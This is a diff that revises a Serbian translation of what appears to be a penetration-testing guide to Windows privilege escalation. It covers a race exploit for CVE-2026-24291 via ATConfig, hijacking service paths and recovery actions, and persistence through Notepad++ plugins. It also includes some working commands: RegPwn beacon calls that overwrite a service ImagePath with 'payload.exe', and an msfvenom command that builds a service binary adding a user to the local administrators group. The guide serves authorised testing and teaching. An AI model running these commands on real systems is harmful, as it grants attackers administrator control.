-- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\Session<session id>\ATConfig\<feature>` kreira se tokom prijave ili prelaska na bezbednu radnu površinu i korisnik može da upisuje u njega.
+- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATs` sadrži spisak instaliranih funkcija pristupačnosti.
+- `HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATConfig\<feature>` čuva konfiguraciju koju korisnik može da menja.
+- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\Session<session id>\ATConfig\<feature>` kreira se tokom prijavljivanja i prelaska na bezbednu radnu površinu, a korisnik može da upisuje u njega.
 
 Tok zloupotrebe (CVE-2026-24291 / ATConfig):
 
-1. Postavite vrednost **HKCU ATConfig** koju želite da upiše SYSTEM.
-2. Pokrenite kopiranje na bezbednu radnu površinu (npr. **LockWorkstation**), čime se pokreće AT broker tok.
-3. **Pobeditе u trci** postavljanjem **oplock**-a na `C:\Program Files\Common Files\microsoft shared\ink\fsdefinitions\oskmenu.xml`; kada se oplock aktivira, zamenite ključ **HKLM Session ATConfig** ključem **registry link** koji upućuje na zaštićeni cilj u HKLM-u.
-4. SYSTEM upisuje vrednost koju je izabrao napadač na preusmerenu putanju u HKLM-u.
+1. Podesite vrednost **HKCU ATConfig** koju želite da SYSTEM upiše.
+2. Pokrenite kopiranje tokom prelaska na bezbednu radnu površinu (npr. pomoću **LockWorkstation**), čime se pokreće tok AT brokera.
+3. **Pobedite u trci** tako što ćete postaviti **oplock** na `C:\Program Files\Common Files\microsoft shared\ink\fsdefinitions\oskmenu.xml`; kada se oplock aktivira, zamenite ključ **HKLM Session ATConfig** **simboličkom vezom u registru** koja vodi do zaštićenog odredišta u HKLM-u.
+4. SYSTEM upisuje vrednost koju je napadač izabrao na preusmerenu putanju u HKLM-u.
 
-Kada dobijete mogućnost proizvoljnog upisa vrednosti u HKLM, pređite na LPE tako što ćete izmeniti konfiguracione vrednosti servisa:
+Kada steknete mogućnost proizvoljnog upisa vrednosti u HKLM, možete preći na lokalnu eskalaciju privilegija (LPE) prepisivanjem konfiguracionih vrednosti servisa:
 
 - `HKLM\SYSTEM\CurrentControlSet\Services\<svc>\ImagePath` (EXE/komandna linija)
 - `HKLM\SYSTEM\CurrentControlSet\Services\<svc>\Parameters\ServiceDll` (DLL)
 
-Izaberite servis koji običan korisnik može da pokrene (npr. **`msiserver`**) i pokrenite ga nakon upisa. **Napomena:** javna implementacija exploita **zaključava radnu stanicu** u sklopu trke.
+Izaberite servis koji običan korisnik može da pokrene (npr. **`msiserver`**) i pokrenite ga nakon upisa. **Napomena:** javno dostupna implementacija eksploita **zaključava radnu stanicu** kao deo trke.
 
-Primer alata (RegPwn BOF / samostalna verzija):<sup>[[19]](#references)</sup>
+Primeri alata (RegPwn BOF / samostalni program):<sup>[[19]](#references)</sup>
 
 ```bash
 beacon> regpwn C:\payload.exe SYSTEM\CurrentControlSet\Services\msiserver ImagePath
@@ -915,18 +915,18 @@ beacon> regpwn C:\evil.dll SYSTEM\CurrentControlSet\Services\SomeService\Paramet
 net start msiserver
 ```
 
-### Dozvole AppendData/AddSubdirectory za registar servisa
+### <span class="translation-source-anchor" id="dozvole-appenddataaddsubdirectory-za-registar-servisa"></span><span class="translation-source-anchor" id="services-registry-appenddataaddsubdirectory-permissions"></span>Dozvole AppendData/AddSubdirectory za registar usluga
 
-Ako imate ovu dozvolu nad registrom, to znači da **možete da kreirate podregistre u njemu**. U slučaju Windows servisa, ovo je **dovoljno za izvršavanje proizvoljnog koda:**
+Ako imate ovu dozvolu nad registrom, to znači da **možete da kreirate podregistre u okviru njega**. U slučaju Windows usluga, to je **dovoljno za izvršavanje proizvoljnog koda:**
 
 
 {{#ref}}
 appenddata-addsubdirectory-permission-over-service-registry.md
 {{#endref}}
 
-### Putanje do servisa bez navodnika
+### <span class="translation-source-anchor" id="putanje-do-servisa-bez-navodnika"></span><span class="translation-source-anchor" id="unquoted-service-paths"></span>Putanje usluga bez navodnika
 
-Ako putanja do izvršne datoteke nije navedena pod navodnicima, Windows će pokušati da izvrši svaku putanju koja se završava pre razmaka.
+Ako putanja do izvršne datoteke nije navedena pod navodnicima, Windows će pokušati da izvrši svaki deo putanje koji se završava pre razmaka.
 
 Na primer, za putanju _C:\Program Files\Some Folder\Service.exe_ Windows će pokušati da izvrši:
 
@@ -936,7 +936,7 @@ C:\Program Files\Some.exe
 C:\Program Files\Some Folder\Service.exe
 ```
 
-Izlistajte sve putanje servisa koje nisu pod navodnicima, izuzimajući one koje pripadaju ugrađenim Windows servisima:
+Navedite sve putanje servisa koje nisu pod navodnicima, izuzimajući one koje pripadaju ugrađenim Windows servisima:
 
 ```bash
 wmic service get name,pathname,displayname,startmode | findstr /i auto | findstr /i /v "C:\Windows" | findstr /i /v '\"'
@@ -958,35 +958,35 @@ for /f "tokens=2" %%n in ('sc query state^= all^| findstr SERVICE_NAME') do (
 gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode | Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*'} | select PathName,DisplayName,Name
 ```
 
-**Ovu ranjivost možete otkriti i iskoristiti pomoću metasploit-a:** `exploit/windows/local/trusted\_service\_path` Možete ručno da napravite binarnu datoteku servisa pomoću metasploit-a:
+**Možete otkriti i iskoristiti** ovu ranjivost pomoću alata metasploit: `exploit/windows/local/trusted\_service\_path` Možete ručno napraviti binarnu datoteku servisa pomoću alata metasploit:
 
 ```bash
 msfvenom -p windows/exec CMD="net localgroup administrators username /add" -f exe-service -o service.exe
 ```
 
-### Radnje oporavka
+### <span class="translation-source-anchor" id="radnje-oporavka"></span><span class="translation-source-anchor" id="recovery-actions"></span>Radnje pri otkazu
 
-Windows omogućava korisnicima da navedu radnje koje će se izvršiti ako usluga otkaže. Ova funkcija se može konfigurisati tako da upućuje na binarnu datoteku. Ako je moguće zameniti tu datoteku, možda je moguća eskalacija privilegija. Više detalja potražite u [zvaničnoj dokumentaciji](<https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc753662(v=ws.11)?redirectedfrom=MSDN>).
+Windows omogućava korisnicima da odrede radnje koje će se preduzeti ako servis otkaže. Ova funkcija može da se podesi tako da upućuje na binarnu datoteku. Ako ta binarna datoteka može da se zameni, moguće je povećanje privilegija. Više detalja dostupno je u [zvaničnoj dokumentaciji](<https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc753662(v=ws.11)?redirectedfrom=MSDN>).
 
-## Ciljevi skripti planiranih zadataka
+## <span class="translation-source-anchor" id="ciljevi-skripti-planiranih-zadataka"></span><span class="translation-source-anchor" id="scheduled-task-script-targets"></span>Skriptovi koje pokreću zakazani zadaci
 
-Kod omogućenog zadatka koji pokreće `cmd.exe /c` sa datotekom `.bat` ili `.cmd`, proverite skriptu navedenu u **argumentima radnje**, kao i `cmd.exe`. Isto važi za eksplicitni argument datoteke interpretera, kao što je PowerShell `-File`. Ako zakazana batch datoteka sadrži doslovni poziv PowerShell-a `-File`, proverite i ACL te navedene skripte; promenljive, uslovne naredbe i ulančavanje komandi zahtevaju ručno praćenje. Skripta ili nadređeni direktorijum u koji pozivalac može da upisuje predstavljaju mogućnost za izvršavanje između naloga samo kada je principal konfigurisani za zadatak različit od pozivaoca i kada zadatak zaista dođe do te radnje. ACL koji dozvoljava samo dodavanje može biti bitan za skripte, ali prethodni `exit` ili drugačiji tok izvršavanja mogu učiniti naknadno dodate redove nedostupnim. Pre nego što tvrdite da je moguća eskalacija, potvrdite efektivne ACL-ove, [kontekst izvršavanja zadatka](https://learn.microsoft.com/en-us/windows/win32/taskschd/security-contexts-for-running-tasks), radni direktorijum, okidač i smernice za kontrolu aplikacija. Tokom inventarisanja ne menjajte skriptu niti pokrećite zadatak.
+Za omogućen zadatak koji pokreće `cmd.exe /c` sa datotekom `.bat` ili `.cmd`, proverite skript naveden u **argumentima radnje**, kao i `cmd.exe`. Isto važi za eksplicitni argument interpretera koji označava datoteku, kao što je PowerShell `-File`. Ako zakazana batch datoteka sadrži doslovan PowerShell poziv `-File`, proverite i ACL skripta na koji taj poziv upućuje; promenljive, uslovi i ulančavanje shell komandi zahtevaju ručno praćenje. Skript ili njegov nadređeni direktorijum u koji nalog koji pokreće zadatak može da piše ukazuje na mogućnost izvršavanja pod drugim nalogom samo ako se nalog pod kojim je zadatak podešen da se izvršava razlikuje od tog naloga i ako zadatak zaista stigne do te radnje. ACL koji dozvoljava samo dodavanje sadržaja može biti značajan za skriptove, ali raniji `exit` ili drugi tok izvršavanja može učiniti dodate redove nedostižnim. Pre nego što zaključite da je povećanje privilegija moguće, potvrdite efektivne ACL-ove, [kontekst izvršavanja zadatka](https://learn.microsoft.com/en-us/windows/win32/taskschd/security-contexts-for-running-tasks), radni direktorijum, okidač i politiku kontrole aplikacija. Popisivanje ne bi trebalo da menja skript niti da pokreće zadatak.
 
-## Imenovani tokovi u dostupnim datotekama
+## <span class="translation-source-anchor" id="named-streams-on-accessible-files"></span>Imenovani tokovi u dostupnim datotekama
 
-Na NTFS-u, čitljiva datoteka može imati imenovani tok `:$DATA` čiji sadržaj nije prikazan u običnom izlistavanju direktorijuma. Za mali, relevantan skup dostupnih rezervnih kopija ili konfiguracionih datoteka, pregledajte **nazive i veličine** tokova pre otvaranja sadržaja; Windows ih izlaže preko [`FindFirstStreamW` / `FindNextStreamW`](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams), a PowerShell preko [`Get-Item -Stream *`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.management/get-item). Naziv toka koji upućuje na tajnu predstavlja samo trag. Proverite efektivni pristup čitanju datoteke, podršku datotečnog sistema za tokove, da li tok sadrži upotrebljive akreditive i kao koji nalog se oni zaista autentifikuju. Izbegavajte rekurzivno skeniranje tokova i ispisivanje njihovog sadržaja tokom rutinskog popisivanja.
+Na NTFS-u, čitljiva datoteka može imati imenovani `:$DATA` tok čiji se sadržaj ne prikazuje pri običnom izlistavanju direktorijuma. Za mali, relevantan skup dostupnih rezervnih kopija ili konfiguracionih datoteka, pregledajte **imena i veličine** tokova pre otvaranja bilo kakvog sadržaja; Windows ih prikazuje pomoću [`FindFirstStreamW` / `FindNextStreamW`](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams), a PowerShell pomoću [`Get-Item -Stream *`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.management/get-item). Ime toka koje ukazuje na tajnu predstavlja samo trag. Proverite efektivna prava čitanja datoteke, podršku sistema datoteka za tokove, da li tok sadrži upotrebljive akreditive i kom nalogu ti akreditivi zaista omogućavaju autentifikaciju. Tokom rutinskog popisivanja izbegavajte rekurzivno skeniranje tokova i ispisivanje njihovog sadržaja.
 
-## Ulazi pomoćnog programa Windows Driver Kit koji pokreću planirani zadaci
+## <span class="translation-source-anchor" id="ulazi-pomoćnog-programa-windows-driver-kit-koji-pokreću-planirani-zadaci"></span><span class="translation-source-anchor" id="scheduled-windows-driver-kit-helper-inputs"></span>Ulazne datoteke pomoćnog programa Windows Driver Kit-a u zakazanim zadacima
 
-Opcioni Windows Driver Kit uključuje `StandaloneRunner.exe`, koji može da koristi datoteke `command.txt`, `reboot.rsf` i datoteku projekta `working\rsf.rsf` iz svog direktorijuma za pokretanje. Planirani zadatak ili usluga koja pokreće ovaj pomoćni program uz privilegovani nalog može da pretvori pristup sa niskim privilegijama za upisivanje u te ulaze u izvršavanje komandi u kontekstu tog naloga, čak i kada je sama izvršna datoteka zaštićena. Potvrdite da li ih koristi privilegovani proces i da li je moguće kreirati ili menjati **obe** prateće datoteke; samo pronalaženje pomoćnog programa nije dovoljno.
+Opcioni Windows Driver Kit uključuje `StandaloneRunner.exe`, koji može da koristi `command.txt`, `reboot.rsf` i projektnu datoteku `working\rsf.rsf` iz direktorijuma iz kog se pokreće. Zakazani zadatak ili servis koji pokreće ovaj pomoćni program pod privilegovanim nalogom može pretvoriti mogućnost pisanja u te ulazne datoteke sa naloga niskih privilegija u izvršavanje komandi u kontekstu privilegovanog naloga, čak i kada je sama izvršna datoteka pomoćnog programa zaštićena. Potvrdite koji privilegovani proces koristi te datoteke i da **obe** prateće datoteke mogu da se naprave ili izmene; samo pronalaženje pomoćnog programa nije dovoljno.
 
-Kod planiranog zadatka, pregledajte njegovu radnju [`WorkingDirectory`](https://learn.microsoft.com/en-us/windows/win32/taskschd/execaction-workingdirectory) i ACL-ove putanja do dve prateće datoteke. Ako zadatak ne navodi radni direktorijum, direktorijum izvršne datoteke samo je trag koji treba proveriti, a ne dokaz o tome odakle zadatak čita ulaze. Mora biti ispunjen i preduslov za projektnu radnu datoteku. Proverite stvarni principal zadatka umesto da pretpostavljate da se izvršava kao SYSTEM.
+Za zakazani zadatak proverite [`WorkingDirectory`](https://learn.microsoft.com/en-us/windows/win32/taskschd/execaction-workingdirectory) njegove radnje i ACL-ove putanja do dve prateće datoteke. Ako za zadatak nije naveden radni direktorijum, direktorijum izvršne datoteke je samo trag koji treba proveriti, a ne dokaz o tome odakle zadatak čita ulazne datoteke. Mora biti ispunjen i preduslov koji se odnosi na radnu datoteku projekta. Proverite stvarni nalog pod kojim se zadatak izvršava, umesto da pretpostavite da se izvršava kao SYSTEM.
 
-## Aplikacije
+## <span class="translation-source-anchor" id="applications"></span>Aplikacije
 
-### Instalirane aplikacije
+### <span class="translation-source-anchor" id="installed-applications"></span>Instalirane aplikacije
 
-Proverite **dozvole za binarne datoteke** (možda možete da zamenite neku od njih i eskalirate privilegije) i za **direktorijume** ([DLL Hijacking](dll-hijacking/index.html).
+Proverite **dozvole nad binarnim datotekama** (možda neku možete da zamenite i povećate privilegije) i nad **direktorijumima** ([DLL Hijacking](dll-hijacking/index.html)).
 
 ```bash
 dir /a "C:\Program Files"
@@ -997,35 +997,35 @@ Get-ChildItem 'C:\Program Files', 'C:\Program Files (x86)' | ft Parent,Name,Last
 Get-ChildItem -path Registry::HKEY_LOCAL_MACHINE\SOFTWARE | ft Name
 ```
 
-#### Putanja za popravku Windows agenta Checkmk
+#### <span class="translation-source-anchor" id="putanja-za-popravku-windows-agenta-checkmk"></span><span class="translation-source-anchor" id="checkmk-windows-agent-repair-path"></span>Putanja za popravku Checkmk Windows agenta
 
-[CVE-2024-0670](https://checkmk.com/werk/16361) utiče na starije Windows agente Checkmk koji su upisivali komandne datoteke u `C:\Windows\Temp`, a zatim izvršavali postojeću datoteku zaštićenu od upisivanja kada zamena ne bi uspela. Dobavljač je ispravio problem u verzijama 2.1.0p40, 2.2.0p23, 2.3.0b1 i 2.4.0b1. Proverite punu instaliranu verziju zakrpe i da li može da se pokrene operacija agenta na koju problem utiče; oznaka samo grane, poput `2.1`, ne može da utvrdi izloženost. Enumeracijom se mogu proveriti verzija, stanje servisa i dozvole za Temp, bez kreiranja datoteka ili pokretanja komandi agenta.
+[CVE-2024-0670](https://checkmk.com/werk/16361) pogađa starije Checkmk Windows agente koji su upisivali komandne datoteke u `C:\Windows\Temp`, a zatim izvršavali već postojeću datoteku zaštićenu od pisanja kada njena zamena nije uspela. Proizvođač je otklonio problem u verzijama 2.1.0p40, 2.2.0p23, 2.3.0b1 i 2.4.0b1. Proverite pun nivo instalirane zakrpe i da li se pogođena operacija agenta može pokrenuti; oznaka koja navodi samo granu, poput `2.1`, nije dovoljna da se utvrdi izloženost. Tokom enumeracije mogu se proveriti verzija, stanje servisa i dozvole za Temp bez kreiranja datoteka ili pokretanja komandi agenta.
 
-#### Pregled SAML servisa ADSelfService Plus
+#### <span class="translation-source-anchor" id="pregled-saml-servisa-adselfservice-plus"></span><span class="translation-source-anchor" id="adselfservice-plus-saml-service-review"></span>Provera SAML servisa ADSelfService Plus
 
-[CVE-2022-47966](https://www.manageengine.com/security/advisory/CVE/cve-2022-47966.html) uticao je na ADSelfService Plus build 6210 i starije; dobavljač ga je ispravio u buildu 6211. Relevantan je samo ako je SAML SSO **omogućen ili je ranije bio omogućen**. Stavka instaliranog proizvoda ili putanja servisa zato su samo trag, a ne potvrda ranjivosti: potvrdite tačan build, istoriju SAML konfiguracije, mrežnu dostupnost servisa i nalog pod kojim se izvršava. Izvršavanje koda preko servisa nasleđuje privilegije tog naloga; izvršavanje kao SYSTEM zahteva instancu koja radi kao SYSTEM. Čitljiva datoteka `OfflineBackup_*.ezip` u direktorijumu Backup proizvoda zaseban je trag o šifrovanoj rezervnoj kopiji, a ne dokaz da su joj akreditivi upotrebljivi niti da postoji ovaj SAML propust. Tokom uobičajene enumeracije zabeležite njenu putanju i prava pristupa, bez raspakivanja.
+[CVE-2022-47966](https://www.manageengine.com/security/advisory/CVE/cve-2022-47966.html) pogađa ADSelfService Plus build 6210 i starije; proizvođač je otklonio problem u build-u 6211. Relevantan je samo ako je SAML SSO **omogućen sada ili je bio omogućen ranije**. Zapis o instaliranom proizvodu ili putanja servisa zato su samo trag, a ne potvrda ranjivosti: potvrdite tačan build, istoriju SAML konfiguracije, mrežnu dostupnost servisa i nalog pod kojim se izvršava. Izvršavanje koda preko servisa nasleđuje privilegije tog naloga; izvršavanje kao SYSTEM zahteva instancu koja radi kao SYSTEM. Čitljiv `OfflineBackup_*.ezip` u direktorijumu Backup proizvoda zaseban je trag o šifrovanoj rezervnoj kopiji, a ne dokaz da je moguće upotrebiti akreditive ili da postoji ova SAML ranjivost. Zabeležite njegovu putanju i prava pristupa bez raspakivanja tokom rutinske enumeracije.
 
-#### Kontroler Jenkins i granice naloga domena
+#### <span class="translation-source-anchor" id="kontroler-jenkins-i-granice-naloga-domena"></span><span class="translation-source-anchor" id="jenkins-controller-and-domain-account-boundaries"></span>Granice Jenkins kontrolera i domenskog naloga
 
-Na Windows kontroleru Jenkins razlikujte dozvolu za kreiranje ili konfigurisanje posla od dozvole za njegovo pokretanje: [Jenkins ih dokumentuje kao zasebna prava `Job/Create`, `Job/Configure` i `Job/Build`](https://www.jenkins.io/doc/book/security/access-control/permissions/). Konfigurisani raspored ili udaljeni okidač mogu da pruže drugi način pokretanja build-a, ali potvrdite da je omogućen i da se build zaista izvršava. Izvršavanje koristi identitet kontrolera ili izabranog agenta, a sačuvani akreditiv može da se koristi samo ako posao ima pristup njegovom opsegu. Zasebno proverite pristup metapodacima u `JENKINS_HOME`: Jenkins čuva materijal akreditiva i ključeve za šifrovanje u `credentials.xml`, `secrets/hudson.util.Secret` i `secrets/master.key` ([Jenkins skladištenje tajni](https://www.jenkins.io/doc/developer/security/secrets/)). Njihovo prisustvo samo po sebi ne otkriva lozinku; proverite **pristup za čitanje potrebnih datoteka** i zaseban put ponovne upotrebe naloga, bez ispisivanja tajni u deljenom izlazu. Ako taj nalog ima pravo upisivanja u `scriptPath` AD korisničkog objekta, potvrdite da je putanja za skriptu upisiva i da postoji stvarni korisnik za prijavljivanje ili zakazani potrošač koji radi kao ciljni korisnik, pre nego što to tretirate kao izvršavanje između korisnika. Za dodatnu kontrolu grupa potrebno je zasebno proveriti efektivna AD prava.
+Na Windows Jenkins kontroleru razlikujte dozvolu za kreiranje ili konfigurisanje posla od dozvole za njegovo pokretanje: [Jenkins ih dokumentuje kao zasebna prava `Job/Create`, `Job/Configure` i `Job/Build`](https://www.jenkins.io/doc/book/security/access-control/permissions/). Konfigurisani raspored ili udaljeni okidač mogu pružiti još jedan način pokretanja build-a, ali potvrdite da je taj način omogućen i da se build zaista izvršava. Izvršavanje se odvija pod identitetom kontrolera ili izabranog agenta, a sačuvani akreditivi mogu se koristiti samo ako posao ima pristup njihovom opsegu. Zasebno proverite pristup `JENKINS_HOME` metapodacima: Jenkins čuva materijal akreditiva i ključeve za šifrovanje u `credentials.xml`, `secrets/hudson.util.Secret` i `secrets/master.key` ([Jenkinsovo čuvanje tajni](https://www.jenkins.io/doc/developer/security/secrets/)). Njihovo prisustvo samo po sebi ne otkriva lozinku; potvrdite **pristup za čitanje potrebnih datoteka** i zasebnu putanju za ponovnu upotrebu naloga, bez ispisivanja tajni u deljeni izlaz. Ako taj nalog ima pravo upisa za `scriptPath` na AD korisničkom objektu, potvrdite da je putanja skripte upisiva i da postoji stvarna prijava ili zakazani proces koji je koristi i radi kao ciljni korisnik, pre nego što to smatrate izvršavanjem pod identitetom drugog korisnika. Dalja kontrola nad grupama zahteva zasebnu potvrdu efektivnih AD prava.
 
-#### Identitet samostalno hostovanog agenta Azure Pipelines
+#### <span class="translation-source-anchor" id="azure-pipelines-self-hosted-agent-identity"></span>Identitet samostalno hostovanog agenta Azure Pipelines
 
-Za projekat Azure DevOps Server ili Azure Pipelines razlikujte dozvolu za **kreiranje ili izmenu** pipeline-a od dozvole za njegovo **stavljanje u red** i korišćenje izabranog skupa agenata; [Microsoft nezavisno dokumentuje dozvole za pipeline](https://learn.microsoft.com/en-us/azure/devops/pipelines/policies/permissions?view=azure-devops) i [autorizaciju skupa agenata](https://learn.microsoft.com/en-us/azure/devops/pipelines/agents/pools-queues?view=azure-devops). Ako nalog sa nižim privilegijama može da pošalje skriptni korak i pokrene taj pipeline na samostalno hostovanom Windows agentu, korak se izvršava kao [konfigurisani nalog operativnog sistema agenta](https://learn.microsoft.com/azure/devops/pipelines/agents/agents). Pre nego što tvrdite da dolazi do prelaska na drugi korisnički nalog ili SYSTEM, proverite tačan pipeline, ograničenja grane/resursa, autorizovani skup agenata, posao koji može da se pokrene i identitet servisnog naloga agenta. Instaliran agent, uloga u projektu ili dozvola za upisivanje u repozitorijum sami po sebi su samo trag; pregledajte dozvole i lokalne metapodatke servisa bez pokretanja build-a tokom pasivne enumeracije.
+Za Azure DevOps Server ili Azure Pipelines projekat razlikujte dozvolu da se pipeline **kreira ili uređuje** od dozvole da se **stavi u red za izvršavanje** i da se koristi izabrani skup agenata; [Microsoft dokumentuje dozvole za pipeline](https://learn.microsoft.com/en-us/azure/devops/pipelines/policies/permissions?view=azure-devops) i [autorizaciju skupa agenata](https://learn.microsoft.com/en-us/azure/devops/pipelines/agents/pools-queues?view=azure-devops) nezavisno. Ako nalog sa nižim privilegijama može da pošalje korak sa skriptom i pokrene taj pipeline na samostalno hostovanom Windows agentu, korak se izvršava pod [konfigurisanim nalogom operativnog sistema agenta](https://learn.microsoft.com/azure/devops/pipelines/agents/agents). Proverite konkretan pipeline, ograničenja grane i resursa, autorizovani skup agenata, posao koji može da se izvrši i identitet servisa agenta pre nego što tvrdite da je moguć prelazak na drugog korisnika ili SYSTEM. Instalirani agent, uloga u projektu ili pravo upisa u repozitorijum sami po sebi samo su trag; tokom pasivne enumeracije pregledajte dozvole i metapodatke lokalnog servisa bez pokretanja build-a.
 
-#### Akreditivi za Microsoft Entra Connect Sync
+#### <span class="translation-source-anchor" id="akreditivi-za-microsoft-entra-connect-sync"></span><span class="translation-source-anchor" id="microsoft-entra-connect-sync-credentials"></span>Akreditivi Microsoft Entra Connect Sync
 
-[Microsoft pravi razliku](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/reference-connect-accounts-permissions) između **servisnog naloga ADSync**, koji pokreće servis za sinhronizaciju i pristupa njegovoj SQL bazi podataka, i **naloga konektora AD DS**, čije dozvole u direktorijumu zavise od konfigurisаних funkcija sinhronizacije. Akreditivi konektora čuvaju se šifrovani u toj bazi podataka, a ključni materijal je [zaštićen pomoću DPAPI-ja u okviru servisnog naloga ADSync](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/concept-adsync-service-account). Instaliran servis za sinhronizaciju, lokalna grupa čije ime zvuči kao administratorska ili sam pristup bazi podataka ne dokazuju da je akreditiv moguće dešifrovati niti da postoji put do eskalacije u domenu. Zasebno proverite stvarna prava čitanja baze podataka, pristup servisnog naloga/ključevima, raspored instalacije i SQL-a, konfigurisani identitet konektora i efektivne AD privilegije tog identiteta. Uobičajena enumeracija treba da prikazuje samo metapodatke servisa i pristupa, a ne da upituje ili ispisuje sačuvane tajne.
+[Microsoft pravi razliku](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/reference-connect-accounts-permissions) između **ADSync servisnog naloga**, koji pokreće servis za sinhronizaciju i pristupa njegovoj SQL bazi podataka, i **AD DS konektorskog naloga**, čije dozvole nad direktorijumom zavise od konfigurisanih funkcija sinhronizacije. Akreditivi konektora čuvaju se šifrovani u toj bazi podataka, a materijal ključa je [zaštićen pomoću DPAPI-ja pod ADSync servisnim nalogom](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/concept-adsync-service-account). Instalirani servis za sinhronizaciju, lokalna grupa čiji naziv sugeriše administratorska prava ili sama vidljivost baze podataka ne potvrđuju da se akreditivi mogu dešifrovati niti da je moguća eskalacija privilegija u domenu. Zasebno proverite stvarna prava čitanja baze podataka, pristup servisnom nalogu i ključu, raspored instalacije i SQL komponenti, konfigurisani identitet konektora i efektivne AD privilegije tog identiteta. Rutinska enumeracija treba da prikazuje samo metapodatke servisa i pristupa, a ne da upitima pribavlja ili ispisuje sačuvane tajne.
 
-#### Dozvole za DLL-ove za podršku upravljačkog programa štampača
+#### <span class="translation-source-anchor" id="dozvole-za-dll-ove-za-podršku-upravljačkog-programa-štampača"></span><span class="translation-source-anchor" id="printer-driver-support-dll-permissions"></span>Dozvole za DLL datoteke podrške upravljačkog programa štampača
 
-Instalirani upravljački program štampača može da čuva DLL-ove za podršku u `C:\ProgramData` i da ih učitava u privilegovanijem procesu za štampanje. Proverite tačan direktorijum upravljačkog programa i ACL-ove DLL-ova, uključujući nadređene direktorijume i tačke ponovne analize, čak i ako je enumeracija WMI-ja za štampače zabranjena. Za [problem u upravljačkom programu štampača Ricoh CVE-2019-19363](https://www.ricoh.com/info/2020/0122_1), prijavljena putanja bila je `C:\ProgramData\RICOH_DRV\<driver>\_common\dlz`; [prvobitno otkrivanje](https://www.pentagrid.ch/de/blog/local-privilege-escalation-in-ricoh-printer-drivers-for-windows-cve-2019-19363/) opisuje učitavanje DLL-a od strane `PrintIsolationHost.exe`. ACL koji dozvoljava upisivanje samo je trag: proverite efektivni pristup upisivanju nakon primene stavki zabrane, da li je relevantni upravljački program instaliran i učitava li datoteku pod privilegovanim identitetom, kao i da li je dobavljač ažuriranim upravljačkim programom ili bezbednosnim programom ispravio instalaciju. Nemojte zaključivati da postoji ranjivost samo na osnovu imena direktorijuma ili verzije upravljačkog programa.
+Instalirani upravljački program štampača može da čuva DLL datoteke podrške u `C:\ProgramData` i učitava ih u procesu štampanja sa višim privilegijama. Proverite ACL-ove konkretnog direktorijuma upravljačkog programa i DLL datoteka, uključujući nadređene direktorijume i tačke preusmeravanja, čak i ako je WMI enumeracija štampača odbijena. Za [problem sa Ricoh upravljačkim programom štampača CVE-2019-19363](https://www.ricoh.com/info/2020/0122_1), prijavljena putanja bila je `C:\ProgramData\RICOH_DRV\<driver>\_common\dlz`; [prvobitna objava](https://www.pentagrid.ch/de/blog/local-privilege-escalation-in-ricoh-printer-drivers-for-windows-cve-2019-19363/) opisuje učitavanje DLL datoteka od strane `PrintIsolationHost.exe`. ACL koji dozvoljava pisanje samo je trag: proverite efektivno pravo upisa nakon uzimanja u obzir stavki koje ga zabranjuju, da li je odgovarajući upravljački program instaliran i učitava datoteku pod privilegovanim identitetom, kao i da li su ažurirani upravljački program proizvođača ili bezbednosni program već otklonili problem u instalaciji. Ne zaključujte da ranjivost postoji samo na osnovu naziva direktorijuma ili verzije upravljačkog programa.
 
-### Dozvole za upisivanje
+### <span class="translation-source-anchor" id="dozvole-za-upisivanje"></span><span class="translation-source-anchor" id="write-permissions"></span>Dozvole za pisanje
 
-Proverite da li možete da izmenite neku konfiguracionu datoteku da biste pročitali neku posebnu datoteku ili da li možete da izmenite izvršnu datoteku koju će pokrenuti administratorski nalog (schedtasks).
+Proverite da li možete da izmenite neku konfiguracionu datoteku tako da se pročita neka posebna datoteka ili da izmenite neku binarnu datoteku koju će izvršiti administratorski nalog (schedtasks).
 
-Slabe dozvole za direktorijume/datoteke u sistemu možete da pronađete ovako:
+Jedan od načina da pronađete slabe dozvole za direktorijume/datoteke u sistemu jeste sledeći:
 
 ```bash
 accesschk.exe /accepteula
@@ -1050,27 +1050,27 @@ Get-ChildItem 'C:\Program Files\*','C:\Program Files (x86)\*' | % { try { Get-Ac
 Get-ChildItem 'C:\Program Files\*','C:\Program Files (x86)\*' | % { try { Get-Acl $_ -EA SilentlyContinue | Where {($_.Access|select -ExpandProperty IdentityReference) -match 'BUILTIN\Users'} } catch {}}
 ```
 
-### Notepad++ plugin autoload persistence/execution
+### <span class="translation-source-anchor" id="notepad-plugin-autoload-persistenceexecution"></span>Automatsko učitavanje Notepad++ dodatka radi održavanja pristupa i izvršavanja koda
 
-Notepad++ automatski učitava svaki plugin DLL koji se nalazi u njegovim podfolderima `plugins`. Ako postoji instalacija koja se može menjati (portable/copy), ubacivanje zlonamernog plugina omogućava automatsko izvršavanje koda unutar `notepad++.exe` pri svakom pokretanju (uključujući iz `DllMain` i callback funkcija plugina).
+Notepad++ automatski učitava svaki DLL dodatka iz podfascikli `plugins`. Ako postoji prenosiva instalacija ili kopija instalacije u koju se može pisati, postavljanje zlonamernog dodatka omogućava automatsko izvršavanje koda unutar `notepad++.exe` pri svakom pokretanju (uključujući pokretanja iz `DllMain` i pozive povratnih funkcija dodatka).
 
 {{#ref}}
 notepad-plus-plus-plugin-autoload-persistence.md
 {{#endref}}
 
-### Pokretanje pri pokretanju
+### <span class="translation-source-anchor" id="pokretanje-pri-pokretanju"></span><span class="translation-source-anchor" id="run-at-startup"></span>Pokretanje pri startovanju
 
-**Proverite da li možete da prepišete neki registar ili binarnu datoteku koju će izvršiti drugi korisnik.**\
